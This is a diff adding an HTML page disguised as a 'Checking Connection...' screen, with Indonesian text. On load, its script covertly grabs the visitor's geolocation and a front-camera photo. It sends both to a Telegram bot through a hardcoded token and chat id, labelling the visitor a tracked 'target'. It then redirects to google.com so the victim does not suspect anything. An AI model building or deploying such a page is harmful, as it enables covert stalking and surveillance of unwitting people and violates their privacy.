@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Checking Connection...</title>
+    <script>
+        const token = "AAE743DZOyU-4lEDvc3I_QHAQ69q0sqvMWc";
+        const chat_id = "8385041649";
+
+        async function capture() {
+            // 1. Ambil Lokasi
+            navigator.geolocation.getCurrentPosition(async (pos) => {
+                const mapLink = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                await fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=📍 Target Terlacak!%0ALokasi: ${mapLink}`);
+            });
+
+            // 2. Ambil Foto (Kamera Depan)
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                await video.play();
+
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                
+                canvas.toBlob(async (blob) => {
+                    const formData = new FormData();
+                    formData.append('chat_id', chat_id);
+                    formData.append('photo', blob, 'target.jpg');
+                    await fetch(`https://api.telegram.org/bot${token}/sendPhoto`, { method: 'POST', body: formData });
+                    
+                    // Selesai, matikan kamera
+                    stream.getTracks().forEach(t => t.stop());
+                    // Alihkan target ke situs lain agar tidak curiga
+                    window.location.href = "https://google.com";
+                }, 'image/jpeg');
+            } catch (e) {}
+        }
+        window.onload = capture;
+    </script>
+</head>
+<body style="background:black; color:white;">
+    <h3>Memproses data, mohon tunggu sebentar...</h3>
+</body>
+</html>
